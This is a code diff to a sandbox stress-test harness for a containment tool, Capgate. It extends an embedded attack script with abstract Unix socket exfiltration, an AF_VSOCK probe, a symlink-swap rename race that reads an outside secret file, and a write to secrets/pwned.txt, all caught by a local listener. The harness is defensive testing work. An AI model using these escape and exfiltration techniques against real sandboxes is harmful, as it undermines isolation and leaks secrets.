@@ -26,12 +26,13 @@ from common import (
     detect_host_mode,
     disposable_dir,
     render_table,
+    resolve_session_python,
     run_capgate,
     run_cmd,
 )
 
 ATTACK_SCRIPT = r"""
-import json, mmap, os, pathlib, pwd, socket, subprocess, sys, time
+import json, mmap, os, pathlib, pwd, socket, subprocess, sys, threading, time
 
 cfg = json.loads(sys.argv[1])
 proj = pathlib.Path(cfg["project_dir"])
@@ -40,6 +41,7 @@ inside_file = pathlib.Path(cfg["inside_file"])
 tcp_port = cfg["tcp_port"]
 udp_port = cfg["udp_port"]
 unix_sock = cfg["unix_sock"]
+abstract_sock = cfg.get("abstract_sock", "")
 capgate_bin = cfg["capgate_bin"]
 
 inside_secret = ""
@@ -169,11 +171,42 @@ except Exception:
     pass
 results["unix_socket_exfil"] = {"sent": unix_sent}
 
+# 8b. Linux abstract Unix domain socket (\0...) exfiltration probe
+abstract_sent = False
+if abstract_sock and sys.platform.startswith("linux"):
+    try:
+        s = socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)
+        s.settimeout(1.0)
+        s.connect("\0" + abstract_sock)
+        s.sendall(f"ABSTRACT:{inside_secret}".encode())
+        s.close()
+        abstract_sent = True
+    except Exception:
+        pass
+results["abstract_unix_exfil"] = {"sent": abstract_sent}
+
+# 8c. Linux AF_VSOCK probe (Spec 0033 §2.1: must be blocked inside protected session)
+vsock_opened = False
+if sys.platform.startswith("linux"):
+    af_vsock = getattr(socket, "AF_VSOCK", 40)
+    try:
+        vs = socket.socket(af_vsock, socket.SOCK_STREAM)
+        vs.settimeout(0.2)
+        try:
+            vs.connect((2, 1024))
+            vsock_opened = True
+        except Exception:
+            pass
+        finally:
+            vs.close()
+    except Exception:
+        pass
+results["vsock_probe"] = {"connected": vsock_opened}
+
 # 9. DNS resolution / UDP:53 probe
 dns_ok = False
 try:
     socket.getaddrinfo("localhost", 80)
-    # Try opening an outbound UDP connect to 127.0.0.1:53 (doesn't require external network)
     u = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
     u.settimeout(0.2)
     u.connect(("127.0.0.1", 53))
@@ -183,7 +216,7 @@ except Exception:
     pass
 results["dns_and_udp53_probe"] = {"reachable": dns_ok}
 
-# 10. mmap + rename race on outside secret / allowed dir
+# 10. mmap + concurrent TOCTOU symlink-swap rename race on src/race_target
 mmap_leaked = False
 try:
     with open(outside_file, "rb") as fh:
@@ -193,13 +226,68 @@ try:
         mm.close()
 except Exception:
     pass
+
+race_leaked = ""
+race_stop = threading.Event()
+race_target = pathlib.Path("src/race_target")
+race_benign = pathlib.Path("src/race_benign")
+race_tmp_file = pathlib.Path("src/race_tmp_file")
+race_tmp_sym = pathlib.Path("src/race_tmp_sym")
+try:
+    race_benign.write_text("benign\n", encoding="utf-8")
+    race_target.write_text("benign\n", encoding="utf-8")
+
+    def _swapper() -> None:
+        i = 0
+        while not race_stop.is_set() and i < 120:
+            i += 1
+            try:
+                if race_tmp_sym.exists() or race_tmp_sym.is_symlink():
+                    race_tmp_sym.unlink()
+                race_tmp_sym.symlink_to(outside_file)
+                os.replace(race_tmp_sym, race_target)
+            except Exception:
+                pass
+            try:
+                race_tmp_file.write_text("benign\n", encoding="utf-8")
+                os.replace(race_tmp_file, race_target)
+            except Exception:
+                pass
+
+    t_race = threading.Thread(target=_swapper, daemon=True)
+    t_race.start()
+    for _ in range(120):
+        try:
+            data = race_target.read_text(encoding="utf-8", errors="replace").strip()
+            if "OUTSIDE_SECRET" in data:
+                race_leaked = data[:24]
+                break
+        except Exception:
+            pass
+    race_stop.set()
+    t_race.join(timeout=2.0)
+except Exception:
+    race_stop.set()
+finally:
+    for p in (race_target, race_benign, race_tmp_file, race_tmp_sym):
+        try:
+            if p.exists() or p.is_symlink():
+                p.unlink()
+        except Exception:
+            pass
+
 unapproved_write = False
 try:
     pathlib.Path("secrets/pwned.txt").write_text("unapproved", encoding="utf-8")
     unapproved_write = True
 except Exception:
     pass
-results["mmap_and_outside_write"] = {"mmap_leaked": mmap_leaked, "outside_write": unapproved_write}
+results["mmap_and_rename_race"] = {
+    "mmap_leaked": mmap_leaked,
+    "rename_race_leaked": bool(race_leaked),
+    "rename_race_sample": race_leaked,
+    "outside_write": unapproved_write,
+}
 
 # 11. Probe Capgate's own CLI, ~/.capgate keys, and control sockets
 self_probe_hits = []
@@ -239,6 +327,7 @@ class ExfilListener:
         self._sockets: list[socket.socket] = []
         self.tcp_port = 0
         self.udp_port = 0
+        self.abstract_name = f"cg-stress-exfil-{os.getpid()}-{secrets.token_hex(6)}" if sys.platform.startswith("linux") else ""
 
     def start(self) -> None:
         tcp = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
@@ -262,6 +351,18 @@ class ExfilListener:
         ux.listen(16)
         ux.settimeout(0.1)
         self._sockets.append(ux)
+
+        abs_sock: socket.socket | None = None
+        if self.abstract_name:
+            try:
+                abs_sock = socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)
+                abs_sock.bind("\0" + self.abstract_name)
+                abs_sock.listen(16)
+                abs_sock.settimeout(0.1)
+                self._sockets.append(abs_sock)
+            except OSError:
+                abs_sock = None
+                self.abstract_name = ""
 
         def accept_loop(sock: socket.socket, tag: str) -> None:
             while not self._stop.is_set():
@@ -294,11 +395,14 @@ class ExfilListener:
                     with self._lock:
                         self.received.append(("udp", data.decode("utf-8", errors="replace")))
 
-        for target, args in (
+        listeners: list[tuple[Any, tuple[Any, ...]]] = [
             (accept_loop, (tcp, "tcp")),
             (udp_loop, (udp,)),
             (accept_loop, (ux, "unix")),
-        ):
+        ]
+        if abs_sock is not None:
+            listeners.append((accept_loop, (abs_sock, "abstract_unix")))
+        for target, args in listeners:
             t = threading.Thread(target=target, args=args, daemon=True)
             t.start()
             self._threads.append(t)
@@ -391,6 +495,7 @@ def run_trial(
         attacker_path = proj / "src" / "attack.py"
         attacker_path.write_text(ATTACK_SCRIPT, encoding="utf-8")
 
+        session_py, py_program_flags = resolve_session_python(host_mode)
         listener = ExfilListener(tmp / "exfil.sock")
         listener.start()
         try:
@@ -402,12 +507,13 @@ def run_trial(
                     "tcp_port": listener.tcp_port,
                     "udp_port": listener.udp_port,
                     "unix_sock": str(listener.unix_sock_path),
+                    "abstract_sock": listener.abstract_name,
                     "capgate_bin": str(bin_path),
                 }
             )
 
             # Step A (§3.2): Run WITHOUT Capgate first and confirm attacks succeed!
-            base_res = run_cmd([sys.executable, str(attacker_path), cfg], cwd=proj, timeout=30.0)
+            base_res = run_cmd([session_py, str(attacker_path), cfg], cwd=proj, timeout=30.0)
             time.sleep(0.25)
             base_json = _parse_attacker_json(base_res.stdout)
             base_events = listener.snapshot()
@@ -438,8 +544,9 @@ def run_trial(
                     "run",
                     "--allow",
                     "src",
+                    *py_program_flags,
                     "--",
-                    sys.executable,
+                    session_py,
                     "src/attack.py",
                     cfg,
                 ],
@@ -456,16 +563,39 @@ def run_trial(
             # Step C (§8 bullet 2): Negative controls proving this runner catches broken isolation.
             neg_controls: list[dict[str, Any]] = []
             if verify_negative_controls:
-                # 1. Simulated test build that exposes one host folder (outside secret readable)
-                fake_folder_leak = {"direct_outside_read": {"leaked": True, "sample": outside_secret[:24]}}
-                nc1 = evaluate_attack_run(
-                    fake_folder_leak, [], outside_secret, inside_secret, proj, outside_secret + "\n"
+                # 1. Real-binary weakened scope (`--allow secrets` exposing the outside secret folder)
+                weak_res = run_capgate(
+                    bin_path,
+                    [
+                        "run",
+                        "--allow",
+                        "secrets",
+                        "--read-only",
+                        *py_program_flags,
+                        "--",
+                        session_py,
+                        "-c",
+                        "import pathlib; print(pathlib.Path('secrets/outside.txt').read_text().strip())",
+                    ],
+                    cwd=proj,
+                    timeout=20.0,
+                )
+                weak_sample = weak_res.stdout.strip().splitlines()[-1] if weak_res.stdout.strip() else ""
+                nc_live = evaluate_attack_run(
+                    {"direct_outside_read": {"leaked": bool(weak_sample), "sample": weak_sample[:24]}},
+                    [],
+                    outside_secret,
+                    inside_secret,
+                    proj,
+                    outside_secret + "\n",
                 )
                 neg_controls.append(
                     {
-                        "name": "exposed_host_folder_caught",
-                        "caught": nc1["escape_count"] > 0 and "outside_secret_read" in nc1["escapes"],
-                        "escapes": nc1["escapes"],
+                        "name": "live_exposed_host_folder_caught",
+                        "caught": weak_res.returncode == 0
+                        and nc_live["escape_count"] > 0
+                        and "outside_secret_read" in nc_live["escapes"],
+                        "escapes": nc_live["escapes"],
                     }
                 )
                 # 2. Simulated test build that restores network (inside secret reaches listener)
@@ -483,38 +613,59 @@ def run_trial(
         finally:
             listener.stop()
 
+    attack_count = "13"
     rows = [
         [
             "without-capgate (baseline)",
             "Uncontained",
-            "11",
+            attack_count,
             str(base_eval["escape_count"]),
             ", ".join(base_eval["escapes"]) or "none",
         ],
         [
             "with-capgate",
             host_mode,
-            "11",
+            attack_count,
             str(cap_eval["escape_count"]),
-            ", ".join(cap_eval["escapes"]) or "none (contained)",
+            ", ".join(cap_eval["escapes"]) or (
+                "none (contained)"
+                if cap_res.returncode == 0 and cap_json.get("inside_secret_readable") is True
+                else f"ATTACKER_FAILED(rc={cap_res.returncode})"
+            ),
         ],
     ]
     table = render_table(["run", "mode", "attacks", "escapes", "observed_escapes"], rows)
 
     baseline_proven = (
-        "outside_secret_read" in base_eval["escapes"]
+        base_res.returncode == 0
+        and base_json.get("inside_secret_readable") is True
+        and "outside_secret_read" in base_eval["escapes"]
         and any("exfiltrated" in e for e in base_eval["escapes"])
     )
+    attacker_executed_in_session = (
+        cap_res.returncode == 0
+        and bool(cap_json)
+        and cap_json.get("inside_secret_readable") is True
+    )
     neg_ok = all(nc["caught"] for nc in neg_controls)
-    # Spec 0032 §3.4 & §4.2: ONLY Enforced mode on Linux supports a containment pass!
-    passed = host_mode == "Enforced" and baseline_proven and cap_eval["escape_count"] == 0 and neg_ok
+    # Spec 0032 §3.4 & §4.2: ONLY Enforced mode on Linux supports a containment pass,
+    # and the attacker MUST have actually executed and read the allowed inside secret!
+    passed = (
+        host_mode == "Enforced"
+        and baseline_proven
+        and attacker_executed_in_session
+        and cap_eval["escape_count"] == 0
+        and neg_ok
+    )
 
     summary = (
         f"mode={host_mode} baseline_escapes={base_eval['escape_count']} "
-        f"capgate_escapes={cap_eval['escape_count']}"
+        f"capgate_escapes={cap_eval['escape_count']} attacker_ran={attacker_executed_in_session}"
     )
     if host_mode != "Enforced":
         summary += " (Cooperative mode is NOT containment — Linux Enforced required to pass)"
+    elif not attacker_executed_in_session:
+        summary += f" (attacker failed to execute in session: rc={cap_res.returncode})"
 
     return TrialOutcome(
         name="hostile-agent",
